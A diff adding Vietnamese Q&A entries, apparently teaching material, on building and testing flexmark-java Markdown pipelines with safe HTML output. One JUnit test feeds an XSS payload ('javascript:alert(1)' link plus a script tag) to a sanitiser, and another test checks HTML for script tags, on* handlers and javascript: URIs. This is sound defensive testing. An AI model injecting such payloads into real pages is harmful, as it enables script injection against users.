+        knowledge: "Vòng đời xử lý của flexmark gồm phân tích block -> phân tích inline -> post-processing -> rendering. Một extension tùy biến phá vỡ hợp đồng container node (không cho phép parse con hoặc tự kết xuất chuỗi thô thay vì `context.renderChildren(node)`) sẽ vô hiệu hóa toàn bộ cú pháp Markdown chuẩn và các extension khác lồng bên trong."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Khi viết `CustomBlockParser` cho khối cảnh báo (ví dụ `:::warning ... :::`), lập trình viên để `isContainer()` trả về `false` (mặc định của `AbstractBlockParser`) hoặc trong `NodeRenderer` lại gọi `html.text(node.getContentChars())` thay vì `context.renderChildren(node)`.
+          - **Phản ví dụ lỗi:** Với đoạn:
+            ```markdown
+            :::warning
+            Vui lòng xem [chính sách bảo mật](https://docs.internal/sec) trước khi bật.
+            :::
+            ```
+            Extension tự viết nuốt trọn phần thân thành chuỗi văn bản thô, khiến `[chính sách bảo mật](https://docs.internal/sec)` không được phân tích thành node `Link` và mất liên kết hoàn toàn trên HTML.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Container Block Contract + `context.renderChildren(node)` + Test)
+
+          ```java
+          // src/main/java/com/example/docs/CalloutContainerExtension.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.html.HtmlWriter;
+          import com.vladsch.flexmark.html.renderer.NodeRenderer;
+          import com.vladsch.flexmark.html.renderer.NodeRendererContext;
+          import com.vladsch.flexmark.html.renderer.NodeRendererFactory;
+          import com.vladsch.flexmark.html.renderer.NodeRenderingHandler;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.parser.block.*;
+          import com.vladsch.flexmark.util.ast.Block;
+          import com.vladsch.flexmark.util.data.DataHolder;
+          import com.vladsch.flexmark.util.data.MutableDataHolder;
+          import com.vladsch.flexmark.util.sequence.BasedSequence;
+          import org.jetbrains.annotations.NotNull;
+          import org.jetbrains.annotations.Nullable;
+
+          import java.util.Set;
+
+          public class CalloutContainerExtension implements Parser.ParserExtension, HtmlRenderer.HtmlRendererExtension {
+
+              public static class CalloutBlock extends Block {
+                  @Override
+                  public @NotNull BasedSequence[] getSegments() { return EMPTY_SEGMENTS; }
+              }
+
+              static class CalloutBlockParser extends AbstractBlockParser {
+                  private final CalloutBlock block = new CalloutBlock();
+
+                  @Override public Block getBlock() { return block; }
+                  @Override public boolean isContainer() { return true; } // BAT BUOC true de parse tiep block/inline con!
+                  @Override public boolean canContain(ParserState state, BlockParser blockParser, Block block) { return true; }
+
+                  @Override
+                  public BlockContinue tryContinue(ParserState state) {
+                      if (state.getLine().toString().trim().equals(":::")) {
+                          return BlockContinue.finished();
+                      }
+                      return BlockContinue.atIndex(state.getIndex());
+                  }
+              }
+
+              static class CalloutBlockParserFactory extends AbstractBlockParserFactory {
+                  CalloutBlockParserFactory(DataHolder options) { super(options); }
+
+                  @Override
+                  public BlockStart tryStart(ParserState state, MatchedBlockParser matchedBlockParser) {
+                      if (state.getLine().toString().trim().equals(":::warning")) {
+                          return BlockStart.of(new CalloutBlockParser()).atIndex(state.getLineEndIndex());
+                      }
+                      return BlockStart.none();
+                  }
+              }
+
+              @Override public void parserOptions(MutableDataHolder options) {}
+              @Override public void rendererOptions(@NotNull MutableDataHolder options) {}
+
+              @Override
+              public void extend(Parser.Builder parserBuilder) {
+                  parserBuilder.customBlockParserFactory(state -> new CalloutBlockParserFactory(state));
+              }
+
+              @Override
+              public void extend(HtmlRenderer.Builder htmlRendererBuilder, @NotNull String rendererType) {
+                  htmlRendererBuilder.nodeRendererFactory((NodeRendererFactory) options -> new NodeRenderer() {
+                      @Override
+                      public Set<NodeRenderingHandler<?>> getNodeRenderingHandlers() {
+                          return Set.of(new NodeRenderingHandler<>(CalloutBlock.class, (node, context, html) -> {
+                              html.attr("class", "callout-warning").withAttr().tag("div");
+                              // QUAN TRONG: Uy quyen renderChildren de giu nguyen Link, Bold, List ben trong!
+                              context.renderChildren(node);
+                              html.tag("/div");
+                          }));
+                      }
+                  });
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/CalloutContainerExtensionTest.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.data.MutableDataSet;
+          import org.junit.jupiter.api.Test;
+          import java.util.List;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class CalloutContainerExtensionTest {
+
+              @Test
+              void shouldPreserveNestedLinksAndFormattingInsideCustomCalloutBlock() {
+                  var opts = new MutableDataSet().set(Parser.EXTENSIONS, List.of(new CalloutContainerExtension()));
+                  Parser parser = Parser.builder(opts).build();
+                  HtmlRenderer renderer = HtmlRenderer.builder(opts).build();
+
+                  String md = ":::warning\n"
+                            + "Xem **quy định** tại [tài liệu bảo mật](https://docs.internal/sec).\n"
+                            + ":::\n";
+
+                  String html = renderer.render(parser.parse(md));
+                  assertTrue(html.contains("<div class=\"callout-warning\">"));
+                  assertTrue(html.contains("<strong>quy định</strong>"));
+                  assertTrue(html.contains("<a href=\"https://docs.internal/sec\">tài liệu bảo mật</a>"));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5:**
+            ```bash
+            mvn test -Dtest=CalloutContainerExtensionTest
+            ```
+          - **Case biên thực hành:**
+            1. Thử lồng thêm một danh sách (`- Mục 1\n- Mục 2`) hoặc bảng GFM vào bên trong `:::warning ... :::` để kiểm chứng tính kết hợp giữa `CalloutContainerExtension` với các extension khác của flexmark.
+            2. Đảm bảo nếu tác giả quên dòng đóng `:::` cuối file, block parser vẫn đóng sạch sẽ khi hết tài liệu (`closeBlock(ParserState)`).
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        situation: "Một hệ thống kiểm thử Markdown chỉ so sánh chuỗi HTML hoàn toàn giống nhau sau khi nâng cấp thư viện; một bản cập nhật thay khoảng trắng và thứ tự attribute nhưng nội dung hiển thị không đổi, trong khi lỗi mất liên kết thực sự lại khó được nhận ra. Đội QA cần đánh giá kiểm thử snapshot và cách đối chiếu cấu trúc, ý nghĩa cùng an toàn của HTML."
+        resolve: "Chuyển từ so sánh chuỗi HTML byte-for-byte cứng nhắc sang kết hợp hai lớp kiểm thử: dùng trình phân tích HTML (như Jsoup) để chuẩn hóa cây DOM (không phụ thuộc thứ tự attribute hay khoảng trắng vô nghĩa) cho snapshot cấu trúc, đồng thời viết các assertion ngữ nghĩa và an toàn cụ thể (kiểm tra sự tồn tại của thẻ `<a href=\"...\">`, thẻ bảng, heading ID, và xác nhận không còn `<script>` hay `on*` handler). Nhờ vậy vừa tránh báo giả khi nâng cấp thư viện vừa bắt trúng lỗi mất liên kết."
+        knowledge: "Snapshot theo chuỗi thô rất dễ vỡ (brittle) trước các thay đổi hình thức hợp lệ như khoảng trắng, dấu nháy hay thứ tự thuộc tính HTML, dẫn tới thói quen cập nhật mù snapshot và bỏ sót lỗi thực sự. Kiểm thử bền vững cho pipeline Markdown phải kết hợp so khớp cấu trúc DOM chuẩn hóa với kiểm chứng bất biến ngữ nghĩa và bảo mật."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Bộ test dùng `assertEquals(expectedRawHtmlString, actualHtml)` so sánh từng ký tự trắng và thứ tự thuộc tính (`<a rel="nofollow" href="...">` vs `<a href="..." rel="nofollow">`).
+          - **Phản ví dụ lỗi:** Khi nâng cấp phiên bản thư viện hoặc sanitizer, 40 snapshot fail hàng loạt chỉ vì đổi vị trí thuộc tính hoặc thẻ `<br>` vs `<br />`. Lập trình viên quen tay chạy lệnh cập nhật toàn bộ snapshot mà không đọc kỹ, vô tình chấp nhận luôn một snapshot trong đó liên kết quan trọng đã bị mất thành chữ thường.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (`HtmlSemanticSnapshotAssertions` với Jsoup DOM + Security Invariants)
+
+          ```java
+          // src/test/java/com/example/docs/HtmlSemanticSnapshotAssertions.java
+          package com.example.docs;
+
+          import org.jsoup.Jsoup;
+          import org.jsoup.nodes.Attribute;
+          import org.jsoup.nodes.Document;
+          import org.jsoup.nodes.Element;
+          import org.junit.jupiter.api.Test;
+
+          import java.util.Comparator;
+          import java.util.List;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class HtmlSemanticSnapshotAssertions {
+
+              // Chuan hoa cay DOM: sap xep thuoc tinh theo alphabet va loai bo khoang trang vo nghia
+              static String canonicalizeDom(String html) {
+                  Document doc = Jsoup.parseBodyFragment(html);
+                  doc.outputSettings().prettyPrint(false);
+                  for (Element el : doc.body().getAllElements()) {
+                      List<Attribute> sorted = el.attributes().asList().stream()
+                          .sorted(Comparator.comparing(Attribute::getKey))
+                          .toList();
+                      el.clearAttributes();
+                      sorted.forEach(a -> el.attr(a.getKey(), a.getValue()));
+                  }
+                  return doc.body().html().replaceAll("\\s+", " ").trim();
+              }
+
+              static void assertHtmlSemanticallySafeAndEquivalent(String expectedHtml, String actualHtml) {
+                  // 1. Bat bien an toan XSS (luon kiem tra doc lap voi snapshot!)
+                  Document dom = Jsoup.parseBodyFragment(actualHtml);
+                  assertTrue(dom.select("script, iframe, object").isEmpty(), "Khong duoc chua the nguy hiem");
+                  for (Element el : dom.getAllElements()) {
+                      el.attributes().forEach(attr -> {
+                          assertFalse(attr.getKey().toLowerCase().startsWith("on"), "Cam event handler: " + attr.getKey());
+                          assertFalse(attr.getValue().toLowerCase().contains("javascript:"), "Cam javascript: URI");
+                      });
+                  }
+
+                  // 2. So khop cau truc DOM da chuan hoa (khong vo vi thu tu attribute hay space)
+                  assertEquals(canonicalizeDom(expectedHtml), canonicalizeDom(actualHtml));
+              }
+
+              @Test
+              void shouldIgnoreAttributeOrderDifferencesButCatchMissingLinkAndXss() {
+                  String expected = "<p><a href=\"https://docs.internal\" rel=\"noopener\">Tài liệu</a></p>";
+                  String upgradedOrder = "<p>  <a rel=\"noopener\" href=\"https://docs.internal\">Tài liệu</a></p>";
+                  assertHtmlSemanticallySafeAndEquivalent(expected, upgradedOrder);
+
+                  // Neu bi mat the <a> -> bat duoc ngay lap tuc!
+                  String brokenLostLink = "<p>Tài liệu</p>";
+                  assertThrows(AssertionError.class,
+                      () -> assertHtmlSemanticallySafeAndEquivalent(expected, brokenLostLink));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5:**
+            ```bash
+            mvn test -Dtest=HtmlSemanticSnapshotAssertions
+            ```
+          - **Case biên thực hành:**
+            1. Thử giữ nguyên khoảng trắng bên trong thẻ `<pre><code>` khi chạy `canonicalizeDom(...)` (không dùng `.replaceAll("\\s+", " ")` lên node con của `<pre>`) để vẫn phát hiện lỗi làm hỏng thụt lề bên trong code block.
+            2. Bổ sung các assertion nghiệp vụ tường minh (`assertEquals(2, dom.select("a[href]").size())`, `assertFalse(dom.select("table").isEmpty())`) cho các tài liệu trọng yếu.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        situation: "Một sản phẩm muốn hỗ trợ tài liệu CommonMark, bảng, code block, liên kết, front matter và xuất HTML an toàn trong một pipeline Java; nhóm hiện chỉnh sửa trực tiếp chuỗi Markdown ở nhiều bước nên mỗi thay đổi gây hồi quy khó tái hiện. Người học cần xác định trách nhiệm của Parser, AST visitor, Formatter và Renderer cùng những điểm kiểm tra độc lập trong luồng xử lý."
+        resolve: "Chuẩn hóa thành pipeline bốn tầng phân tách rõ trách nhiệm trên cùng một cấu hình `DataHolder`: (1) `Parser` chuyển chuỗi Markdown đầu vào thành AST và tách front matter; (2) các `NodeVisitor`/AST transformer thực hiện kiểm tra hoặc biến đổi có cấu trúc (trích mục lục, kiểm duyệt URL, chuẩn hóa link) trên AST thay vì sửa chuỗi bằng regex; (3) `Formatter` chỉ dùng khi cần xuất ngược lại thành Markdown chuẩn hóa; (4) `HtmlRenderer` (kèm `LinkResolver`/HTML sanitizer) tạo HTML an toàn. Thiết kế unit test độc lập tại ranh giới từng tầng (Markdown -> AST, AST -> AST, AST -> HTML an toàn) để cô lập hồi quy nhanh chóng."
+        knowledge: "Chỉnh sửa chuỗi Markdown qua nhiều bước xen kẽ (string-in, string-out) làm mất cấu trúc ngữ pháp và dễ phát sinh lỗi tương tác chéo khó tái hiện. Kiến trúc dựa trên AST của flexmark-java phân định rạch ròi biên nhận văn bản (`Parser`), biến đổi ngữ nghĩa (`NodeVisitor`), chuẩn hóa nguồn (`Formatter`) và kết xuất an toàn (`HtmlRenderer` + sanitizer), giúp từng khâu có thể kiểm thử đơn vị độc lập và kết hợp tin cậy."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Pipeline cũ xử lý theo kiểu chuỗi-ra-chuỗi (*string-in, string-out*): bước 1 dùng regex cắt front matter, bước 2 dùng regex thay URL ảnh, bước 3 chèn mục lục bằng text, rồi mới đưa vào parser/renderer. Mỗi bước đều phá vỡ giả định cú pháp của bước kia.
+          - **Phản ví dụ lỗi:** Khi thêm hỗ trợ bảng GFM hoặc ví dụ code chứa `---` và `![]()`, các bước regex nối tiếp nhau cắt nhầm nội dung tài liệu, tạo lỗi hồi quy dây chuyền không biết hỏng ở khâu nào.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (4-Stage AST Pipeline Service + Layer-Isolated JUnit 5 Tests)
+
+          ```java
+          // src/main/java/com/example/docs/StructuredMarkdownPipeline.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.ast.Heading;
+          import com.vladsch.flexmark.ast.Image;
+          import com.vladsch.flexmark.ext.tables.TablesExtension;
+          import com.vladsch.flexmark.ext.yaml.front.matter.AbstractYamlFrontMatterVisitor;
+          import com.vladsch.flexmark.ext.yaml.front.matter.YamlFrontMatterExtension;
+          import com.vladsch.flexmark.formatter.Formatter;
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.ast.Document;
+          import com.vladsch.flexmark.util.ast.NodeVisitor;
+          import com.vladsch.flexmark.util.ast.VisitHandler;
+          import com.vladsch.flexmark.util.data.DataHolder;
+          import com.vladsch.flexmark.util.data.MutableDataSet;
+          import com.vladsch.flexmark.util.sequence.BasedSequence;
+          import org.jsoup.Jsoup;
+          import org.jsoup.safety.Safelist;
+
+          import java.util.ArrayList;
+          import java.util.List;
+          import java.util.Map;
+
+          public class StructuredMarkdownPipeline {
+
+              public record ProcessedDocument(
+                  Map<String, List<String>> metadata,
+                  List<String> headings,
+                  String safeHtml,
+                  String normalizedMarkdown
+              ) {}
+
+              private final Parser parser;
+              private final Formatter formatter;
+              private final HtmlRenderer renderer;
+              private final Safelist htmlSafelist;
+
+              public StructuredMarkdownPipeline() {
+                  DataHolder options = new MutableDataSet()
+                      .set(Parser.EXTENSIONS, List.of(TablesExtension.create(), YamlFrontMatterExtension.create()))
+                      .set(HtmlRenderer.ESCAPE_HTML, true)
+                      .set(HtmlRenderer.GENERATE_HEADER_ID, true)
+                      .toImmutable();
+
+                  this.parser = Parser.builder(options).build();
+                  this.formatter = Formatter.builder(options).build();
+                  this.renderer = HtmlRenderer.builder(options)
+                      .linkResolverFactory(new SafeUrlLinkResolver.Factory())
+                      .build();
+                  this.htmlSafelist = Safelist.relaxed()
+                      .addAttributes("h1", "id").addAttributes("h2", "id").addAttributes("h3", "id")
+                      .addProtocols("a", "href", "http", "https", "mailto");
+              }
+
+              // Tang 1: Parse Markdown -> AST
+              public Document parse(String markdown) {
+                  return parser.parse(markdown);
+              }
+
+              // Tang 2: Trich xuat & bien doi co cau truc tren AST (khong dung regex chuoi tho!)
+              public Map<String, List<String>> extractFrontMatter(Document doc) {
+                  var visitor = new AbstractYamlFrontMatterVisitor();
+                  visitor.visit(doc);
+                  return visitor.getData();
+              }
+
+              public List<String> transformRelativeImagesAndCollectHeadings(Document doc, String cdnPrefix) {
+                  List<String> headings = new ArrayList<>();
+                  new NodeVisitor(
+                      new VisitHandler<>(Heading.class, h -> headings.add(h.getText().toString())),
+                      new VisitHandler<>(Image.class, img -> {
+                          String url = img.getUrl().toString();
+                          if (url.startsWith("./")) {
+                              img.setUrl(BasedSequence.of(cdnPrefix + url.substring(1)));
+                          }
+                      })
+                  ).visit(doc);
+                  return List.copyOf(headings);
+              }
+
+              // Tang 3 (Tuy chon): Chuan hoa lai Markdown tu AST
+              public String format(Document doc) {
+                  return formatter.render(doc);
+              }
+
+              // Tang 4: Ket xuat HTML an toan qua LinkResolver + Sanitizer
+              public String renderSafeHtml(Document doc) {
+                  return Jsoup.clean(renderer.render(doc), htmlSafelist);
+              }
+
+              public ProcessedDocument process(String rawMarkdown, String cdnPrefix) {
+                  Document doc = parse(rawMarkdown);
+                  Map<String, List<String>> meta = extractFrontMatter(doc);
+                  List<String> headings = transformRelativeImagesAndCollectHeadings(doc, cdnPrefix);
+                  return new ProcessedDocument(meta, headings, renderSafeHtml(doc), format(doc));
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/StructuredMarkdownPipelineTest.java
+          package com.example.docs;
+
+          import org.junit.jupiter.api.Test;
+          import java.util.List;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class StructuredMarkdownPipelineTest {
+
+              @Test
+              void shouldIsolateAndVerifyAllFourPipelineStages() {
+                  String md = "---\ntitle: Kiến trúc Pipeline\n---\n\n"
+                            + "# Tổng quan\n\n"
+                            + "![Hình](./arch.png)\n\n"
+                            + "| Bước | Công cụ |\n|---|---|\n| 1 | Parser |\n\n"
+                            + "[XSS](javascript:alert(1)) <script>evil()</script>\n";
+
+                  var pipeline = new StructuredMarkdownPipeline();
+                  var doc = pipeline.parse(md);
+
+                  // Kiem tra doc lap Tang 2 (Metadata + AST transform)
+                  assertEquals(List.of("Kiến trúc Pipeline"), pipeline.extractFrontMatter(doc).get("title"));
+                  assertEquals(List.of("Tổng quan"), pipeline.transformRelativeImagesAndCollectHeadings(doc, "https://cdn.example"));
+
+                  // Kiem tra doc lap Tang 3 (Formatter)
+                  assertTrue(pipeline.format(doc).contains("https://cdn.example/arch.png"));
+
+                  // Kiem tra doc lap Tang 4 (Safe HTML)
+                  String safeHtml = pipeline.renderSafeHtml(doc);
+                  assertTrue(safeHtml.contains("<table>"));
+                  assertFalse(safeHtml.contains("title:"));
+                  assertFalse(safeHtml.contains("javascript:"));
+                  assertFalse(safeHtml.contains("<script>"));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử độc lập từng tầng của pipeline:**
+            ```bash
+            mvn test -Dtest=StructuredMarkdownPipelineTest
+            ```
+          - **Case biên thực hành:**
+            1. Thử tách `StructuredMarkdownPipeline` thành các unit test riêng cho từng tầng (`parse`, `transform`, `format`, `renderSafeHtml`) để khi phát sinh lỗi hồi quy biết ngay lỗi nằm ở Parser extension, AST visitor hay HTML Sanitizer.
+            2. Đưa nội dung code block chứa `---` và `![Hình](./arch.png)` vào bài test để chứng minh pipeline 4 tầng trên AST miễn nhiễm hoàn toàn với các lỗi regex chuỗi thô.
+        readmeRelated:
+          anchorList: []
